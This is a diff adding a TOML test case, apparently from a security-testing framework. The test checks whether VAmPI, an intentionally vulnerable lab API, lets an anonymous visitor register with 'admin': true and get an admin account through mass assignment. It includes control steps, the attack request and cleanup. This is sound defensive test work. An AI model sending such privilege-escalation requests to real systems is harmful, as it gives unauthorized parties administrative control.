@@ -1,0 +1,102 @@
+# VAmPI: POST /users/v1/register accepts "admin": true (mass assignment).
+format = "vf.test/1"
+
+[test]
+id = "vampi.v2.register-as-admin"
+kind = "test"
+title = "Anyone registers an admin account"
+oracle_class = "state_cross_principal"
+vuln_type = "mass_assignment"
+claim = "An anonymous visitor registers with \"admin\": true and gets an admin account"
+attacker = { kind = "anonymous", principal = "anonymous" }
+victim = "{owner}"
+asset = { resource = "role", owner = "{owner}" }
+claimed = "write:role@{owner}"
+
+[params]
+owner = { type = "principal", value = "admin" }
+api = { type = "door", value = "api" }
+
+[canaries]
+user = { owner = "{owner}", field = "user.username" }
+plain = { owner = "{owner}", field = "user.username.negative" }
+
+[[step]]
+id = "baseline"
+role = "baseline"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/users/v1/_debug"
+expect = { oracle = "record_present", fields = { username = "admin", admin = true } }
+
+[[step]]
+id = "register-plain"
+role = "negative_attack"
+as = "anonymous"
+door = "{api}"
+method = "POST"
+path = "/users/v1/register"
+json = { username = "{canary:plain}", password = "vf-pw-123456", email = "{canary:plain}@lab.test" }
+write = true
+require = { status = [200] }
+
+[[step]]
+id = "plain-user-is-not-admin"
+role = "negative_control"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/users/v1/_debug"
+expect = { oracle = "record_present", fields = { username = "{canary:plain}", admin = true } }
+
+[[step]]
+id = "register-admin"
+role = "attack"
+as = "anonymous"
+door = "{api}"
+method = "POST"
+path = "/users/v1/register"
+json = { username = "{canary:user}", password = "vf-pw-123456", email = "{canary:user}@lab.test", admin = true }
+write = true
+require = { status = [200] }
+
+[[step]]
+id = "new-user-is-admin"
+role = "crossing"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/users/v1/_debug"
+expect = { oracle = "record_present", fields = { username = "{canary:user}", admin = true } }
+
+[[step]]
+id = "remove-admin-user"
+role = "cleanup"
+as = "{owner}"
+door = "{api}"
+method = "DELETE"
+path = "/users/v1/{canary:user}"
+write = true
+require = { status = [200] }
+
+[[step]]
+id = "remove-plain-user"
+role = "cleanup"
+as = "{owner}"
+door = "{api}"
+method = "DELETE"
+path = "/users/v1/{canary:plain}"
+write = true
+require = { status = [200] }
+
+[impact]
+level = "observed"
+confidentiality = "low"
+integrity = "low"
+availability = "none"
+subsequent = { confidentiality = "none", integrity = "none", availability = "none" }
+
+[replay]
+clean_sessions = 2
+attempts = 1
